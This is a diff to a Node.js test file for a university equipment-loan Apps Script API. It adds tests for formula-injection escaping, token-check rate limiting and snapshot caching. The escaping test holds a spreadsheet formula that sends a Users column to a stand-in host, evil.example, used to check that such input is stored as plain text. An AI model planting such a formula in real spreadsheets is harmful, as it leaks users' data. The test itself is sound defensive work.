@@ -1,12 +1,12 @@
 // ทดสอบ API ใน apps-script/ ด้วยตัวจำลอง (node tools/test-api.js)
 process.env.TZ = 'Asia/Bangkok';
 const assert = require('assert');
-const { createEnv } = require('./gas-emulator');
+const { createEnv, testToken } = require('./gas-emulator');
 
 const NOW = Date.parse('2026-12-15T10:00:00+07:00'); // วันอังคาร
 const env = createEnv({ now: NOW, quiet: true, owner: 'admin@ubu.ac.th' });
 const CID = env.props.CLIENT_ID;
-const tok = (email, hd = 'ubu.ac.th', aud = CID, name) => ['test', email, hd, aud, name || email].join('|');
+const tok = (email, hd = 'ubu.ac.th', aud = CID, name) => testToken(email, hd, aud, name);
 let passed = 0;
 const t = (name, fn) => { fn(); passed++; console.log('✓', name); };
 const ok = r => { assert.strictEqual(r.ok, true, JSON.stringify(r.error)); return r; };
@@ -169,6 +169,40 @@ t('สรุปรายสัปดาห์ถึงผู้บริหา�
   assert.match(m.subject, /ex@ubu\.ac\.th/);
   assert.match(m.htmlBody, /R-0408/);
   assert.match(m.htmlBody, /R-0405/, 'R-0405 คืนช้าในสัปดาห์ก่อน');
+});
+
+
+t('กันสูตรในชีต: ข้อความขึ้นต้นด้วย = + - @ ถูกเก็บเป็นข้อความ', () => {
+  const evil = '=IMAGE("https://evil.example/?"&JOIN(",",Users!A:A))';
+  const r = ok(env.post({ action: 'createLoan', token: T1, use: '2026-12-22', ret: '2026-12-22', items: ['6625-001-0012/57'],
+    note: evil, course: '+1+2', sec: '@x', room: '-3' }));
+  const raw = env.sheets.get('Loans')._data.find(x => String(x[0]).includes(r.msg.match(/R-\d+/)[0]));
+  assert.ok(raw.includes("'" + evil) && raw.includes("'+1+2") && raw.includes("'@x") && raw.includes("'-3"), 'มี \' นำหน้าในชีต');
+  const mine = ok(env.post({ action: 'snapshot', token: T1 })).data.reqs.find(x => x.note === evil);
+  assert.ok(mine, 'อ่านกลับมาเป็นข้อความเดิม ไม่มี \' ติดมา');
+  ok(env.post({ action: 'rejectLoan', token: ST, id: mine.id, reason: '=1+1' }));
+  assert.ok(env.sheets.get('Loans')._data.some(x => x.includes("'=1+1")), 'update_ ก็กันด้วย');
+});
+
+t('กันยิงรัว: token ที่ไม่ใช่ JWT ไม่ถาม Google, token เดิมที่ไม่ผ่านไม่ถามซ้ำ', () => {
+  const n0 = env.fetches.length;
+  fail(env.post({ action: 'snapshot', token: 'x'.repeat(500) }), /หมดอายุ/);
+  fail(env.post({ action: 'snapshot', token: 'a.b.c' }), /หมดอายุ/);
+  assert.strictEqual(env.fetches.length, n0, 'ไม่เรียก tokeninfo');
+  const bad = 'eyJhbGciOiJ0ZXN0In0.' + Buffer.from('nope').toString('base64url') + '.' + 'y'.repeat(90);
+  fail(env.post({ action: 'snapshot', token: bad }), /หมดอายุ/);
+  fail(env.post({ action: 'snapshot', token: bad }), /หมดอายุ/);
+  assert.strictEqual(env.fetches.length, n0 + 1, 'ถาม Google ครั้งเดียว');
+});
+
+t('แคช snapshot ของผู้เยี่ยมชม: อ่านจากแคช และล้างทันทีเมื่อมีการบันทึก', () => {
+  const a = ok(env.get('snapshot')).data;
+  assert.ok(env.cache.gsnap_n, 'มีแคช');
+  const no = a.items[1].no;
+  const it = ok(env.post({ action: 'snapshot', token: ST })).data.items.find(i => i.no === no);
+  ok(env.post({ action: 'saveAsset', token: ST, item: Object.assign({}, it, { name: 'ชื่อใหม่ทดสอบแคช' }) }));
+  assert.strictEqual(ok(env.get('snapshot')).data.items.find(i => i.no === no).name, 'ชื่อใหม่ทดสอบแคช');
+  assert.strictEqual(ok(env.get('snapshot')).data.me, null);
 });
 
 t('AuditLog บันทึกทุกการเขียน', () => {
